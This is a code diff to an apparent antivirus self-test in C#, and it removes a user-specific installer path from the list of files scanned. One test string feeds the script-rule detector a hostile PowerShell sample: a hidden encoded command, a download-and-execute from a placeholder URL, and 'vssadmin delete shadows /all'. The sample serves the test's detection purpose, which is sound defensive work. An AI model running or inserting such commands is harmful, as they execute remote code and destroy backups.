@@ -231,8 +231,7 @@ namespace NIsland.Services
             sb.AppendLine("amsi benign: " + Antivirus.AmsiMalware(Encoding.UTF8.GetBytes("Write-Host 'hello world'"), "test.ps1"));
             sb.AppendLine("script rules: " + string.Join(" | ", Antivirus.ScriptRulesForTest("powershell -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA; iex (New-Object Net.WebClient).DownloadString('http://x'); vssadmin delete shadows /all")));
             sb.AppendLine("script rules clean: " + Antivirus.ScriptRulesForTest("Get-ChildItem C:\\ | Sort-Object Length").Count);
-            foreach (var f in new[] { Environment.SystemDirectory + "\\notepad.exe", Environment.SystemDirectory + "\\kernel32.dll", Environment.ProcessPath,
-                                      @"C:\Users\maksym\Desktop\LibreOffice_26.8.0_Win_x86-64.msi" })
+            foreach (var f in new[] { Environment.SystemDirectory + "\\notepad.exe", Environment.SystemDirectory + "\\kernel32.dll", Environment.ProcessPath })
             {
                 if (!File.Exists(f)) continue;
                 sw.Restart();
